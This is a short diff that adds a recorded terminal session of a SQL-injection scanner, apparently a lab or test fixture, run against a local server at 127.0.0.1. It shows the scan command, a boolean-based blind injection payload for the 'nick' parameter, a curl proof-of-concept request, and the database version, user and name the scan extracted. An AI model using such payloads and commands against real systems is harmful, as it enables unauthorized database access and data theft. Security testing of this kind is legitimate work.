@@ -1,0 +1,20 @@
+$ sqlex -u 'http://127.0.0.1:8000/mysql/profile/set?nick=Gaming Mouse' --second-url http://127.0.0.1:8000/mysql/profile -t B -b --flush-session --threads 4 --current-db --banner --current-user
+
+[WARNING] --second-url requires sequential requests; ignoring --threads 4
+[INFO] testing 'GET' parameter 'nick'
+[SUCCESS] 'nick' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 07213=7213-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/profile/set?nick=Gaming%20Mouse%27%20AND%2007213%3D7213--%20wXyW'
+
+[INFO] banner: '8.4.11'
+[INFO] current user: 'root@%'
+[INFO] current database: 'shop'
+
+[STATS] 166 requests in 4.8s
+
+[exit=0] [wall=4.8s]
